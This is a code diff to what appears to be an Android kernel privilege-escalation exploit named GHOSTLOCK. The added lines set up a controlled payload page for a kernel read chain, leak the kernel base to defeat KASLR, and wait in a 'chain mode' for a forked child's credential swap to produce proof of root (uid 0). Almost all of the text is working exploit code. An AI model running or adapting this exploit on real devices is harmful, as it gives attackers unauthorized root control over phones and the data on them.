@@ -174,17 +174,66 @@ int run_exploit(int argc, char **argv) {
   (void)argv;
 
   disable_rseq_for_thread();
+  /* Unique comm so the read chain can find this task in the process list
+   * without needing the pid field offset. */
+  prctl(PR_SET_NAME, "glx9z3q", 0, 0, 0);
   set_unbuffer();
   set_limit();
   log_startup_context();
   init_ashmem_path();
 
   pin_to_core(CORE);
+  {
+    /* Controlled page whose physmap alias the read chain computes. The
+     * page is COW-shared with the race child, so the child walks the
+     * parent's page tables and finds this exact page. */
+    void *pl = mmap(NULL, 0x1000, PROT_READ | PROT_WRITE,
+                    MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (pl != MAP_FAILED) {
+      memset(pl, 0x41, 0x1000);
+      char vb[32];
+      snprintf(vb, sizeof(vb), "%llx", (unsigned long long)pl);
+      setenv("GHOSTLOCK_PAYVA", vb, 1);
+      pr_info("payload page va=%s\n", vb);
+    }
+  }
   if (!slide_leak_kernel_base()) {
     pr_error("slide kaslr leak failed\n");
     return 1;
   }
 
+  if (getenv("GHOSTLOCK_CHAIN")) {
+    /* Cred chain mode: the write already landed (or did not). Do not run
+     * the KernelSnitch route - its brute force panics this build, and the
+     * proof is simply this process now reporting uid 0. Return so the
+     * caller (e.g. `id`) runs with whatever cred it has. */
+    /* The cred swap happens in the forked race child (it owns the newest
+     * task), so wait for its proof before letting this process exit: the
+     * child's console output travels down the same adb shell. */
+    for (int i = 0; i < 150; i++) {
+      int rf = open("/data/local/tmp/rootproof", O_RDONLY | O_CLOEXEC);
+      if (rf >= 0) {
+        char rb[128];
+        ssize_t rn = read(rf, rb, sizeof(rb) - 1);
+        close(rf);
+        if (rn > 0) {
+          rb[rn] = 0;
+          pr_success("chain proof: %s", rb);
+          break;
+        }
+      }
+      usleep(100000);
+    }
+    pr_success("chain mode done pid=%d uid=%d cap_eff=%016llx\n", getpid(),
+               (int)getuid(), (unsigned long long)slide_self_cap_eff());
+    return 0;
+  }
+  if (getenv("GHOSTLOCK_SLIDE_ONLY")) {
+    /* testbed: stop after the slide race so the later stages (whose
+     * addresses are target-specific) never run. */
+    pr_success("slide-only done pid=%d sleep\n", getpid());
+    for (;;) sleep(1);
+  }
   pin_to_core(CORE);
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
 
